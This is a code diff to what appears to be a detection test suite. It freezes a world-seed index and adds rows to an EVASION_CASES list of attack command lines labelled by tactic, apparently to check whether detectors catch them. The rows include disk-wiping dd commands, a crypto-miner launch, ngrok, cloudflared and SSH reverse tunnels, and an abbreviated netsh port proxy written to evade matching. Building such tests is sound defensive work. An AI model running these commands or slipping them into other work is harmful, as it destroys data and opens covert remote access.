@@ -73,7 +73,7 @@ def depth4_world(cfg, tactic: str, part: int = 0, subs=None, bundle: bool = True
     spacing (87 variants and 4 twins were placed, silently). One world per
     tactic fits, and any row that cannot be placed now raises."""
     from .generate import COLLECTOR_OUTAGE_DAY, generate
-    k = sorted(TACTIC_TABLES).index(tactic)
+    k = WORLD_SEED_INDEX[tactic]   # P-DEPTH5: frozen, adding a tactic moves no world
     if subs is None:
         subs = tuple(sorted(TACTIC_TABLES[tactic][0]))
     subs = set(subs)
@@ -309,6 +309,13 @@ EVASION_CASES = [
     ("dd_zero_disk_no_bs", "Impact", "dd if=/dev/zero of=/dev/sdb", True),
     ("dd_zero_disk_reordered", "Impact", "dd of=/dev/sda if=/dev/urandom bs=4M", True),
     ("xmrig_config_file", "Impact", "xmrig.exe -c config.json", False),
+    # v14 P-DEPTH5 (Command and Control)
+    ("ngrok_tcp_tunnel", "Command and Control", "ngrok tcp 3389", False),
+    ("cloudflared_quick_tunnel", "Command and Control", "cloudflared tunnel --url http://localhost:8080", False),
+    ("netsh_portproxy_abbrev", "Command and Control",
+     "netsh i p a v listenport=4444 connectaddress=10.0.5.20 connectport=3389", False),
+    ("ssh_reverse_combined_flags", "Command and Control", "ssh -NfR 8080:localhost:80 t@203.0.113.20", True),
+    ("plink_raw_mode_not_reverse", "Command and Control", "plink.exe -raw -P 23 10.0.0.7", False),
 ]
 
 
